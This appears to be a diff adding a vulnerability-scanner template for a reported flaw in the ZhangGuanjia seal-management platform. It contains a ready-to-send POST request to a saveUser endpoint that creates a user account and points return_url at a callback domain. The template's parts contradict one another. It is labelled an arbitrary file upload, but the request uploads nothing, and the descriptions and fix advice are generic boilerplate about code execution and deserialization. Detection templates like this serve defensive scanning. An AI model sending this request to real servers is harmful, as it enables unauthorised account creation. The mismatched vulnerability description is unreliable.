@@ -1,0 +1,78 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0360
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /api/personSeal_jdy/saveUser.htm
+    Headers: |-
+      Cookie: sid=ed467a70-91e9-450d-a2c1-db1fab8123ad
+      Content-Type: application/json
+    PostData: |-
+      {"op":{},"data":{"mobile":"13333333333","uid":"13333333333","password":"12345
+      6","name":"testuser","return_url":"https://$oobDomain","apisecretkey":"1","_id
+      ":"1","mail_address":"111@qq.com"},"b7o4ntosbfp":"="}
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: ""
+    Logic: ""
+    OobWaitMs: 10000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: CWE-74
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 章管家前台任意文件上传漏洞(XVE-2024-19042)
+    Description: |-
+      章管家是上海建业信息科技股份有限公司推出的一款针对传统印章风险管理提供的整套解决方案的工具。 该系统存在前台任意文件上传漏洞，攻击者成功利用该漏洞可以上传任意文件，从而获得服务器权限。
+      【判定依据（反连 OOB）】payload 里的反连域名已替换为引擎变量 `$oobDomain`，只要目标真的发起了外连，反连平台就会留下 DNS 命中——这是代码/命令真的执行了的硬证据，不需要回显。
+      【使用前提】任务里必须配置了反连平台；未配置时 `$oobDomain` 为空串，payload 里的域名会变成空域名（无害），本模版判否。
+      【原语料域名】语料使用占位域名（已替换）
+    Solution: 禁止把不可信输入交给代码/命令/表达式执行（反序列化、OGNL/SpEL、JNDI 等）；升级受影响组件；在出口侧限制服务器主动外连（可显著降低此类漏洞的可利用性）。
+    AffectedProducts: 指纹：app="章管家-印章智慧管理平台"
+  en:
+    Name: ZhangGuanjia Frontend Arbitrary File Upload (XVE-2024-19042)
+    Description: |-
+      ZhangGuanjia is a tool launched by Shanghai Jianye Information Technology Co., Ltd. that provides a complete solution for traditional seal risk management. The system has a frontend arbitrary file upload vulnerability; an attacker who successfully exploits it can upload arbitrary files and thereby obtain server privileges.
+      [Judgment basis (OOB callback)] The callback domain in the payload has been replaced with the engine variable `$oobDomain`; as long as the target actually initiates an outbound connection, the callback platform records a DNS hit — hard evidence that the code/command was actually executed, no echo needed.
+      [Prerequisite] A callback platform must be configured for the task; when it is not configured, `$oobDomain` is an empty string and the domain in the payload becomes an empty domain (harmless), and this template judges it as not vulnerable.
+      [Original corpus domain] The corpus used a placeholder domain (already replaced)
+    Solution: Do not pass untrusted input to code/command/expression execution (deserialization, OGNL/SpEL, JNDI, etc.); upgrade affected components; restrict the server's active outbound connections on the egress side (this can significantly reduce the exploitability of such vulnerabilities).
+    AffectedProducts: 'Fingerprint: app="章管家-印章智慧管理平台"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
